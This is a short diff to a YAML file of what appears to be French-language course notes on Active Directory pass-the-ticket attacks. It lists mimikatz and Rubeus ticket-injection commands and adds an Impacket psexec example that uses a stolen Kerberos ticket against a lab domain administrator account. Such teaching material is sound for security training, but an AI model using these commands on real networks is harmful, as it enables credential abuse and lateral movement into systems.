@@ -36,4 +36,4 @@ sections:
     points:
       - "mimikatz `kerberos::ptt ticket.kirbi`"
       - "`Rubeus ptt /ticket:ticket.kirbi`"
-      - "Côté Linux : `export KRB5CCNAME=ticket.ccache`"
+      - "Côté Linux : `export KRB5CCNAME=ticket.ccache` puis n'importe quel outil Impacket avec `-k -no-pass`, par exemple `impacket-psexec -k -no-pass domaine.lab/administrateur@srv01.domaine.lab` — avec `-k`, la cible doit être le **nom complet** de la machine, pas son IP."
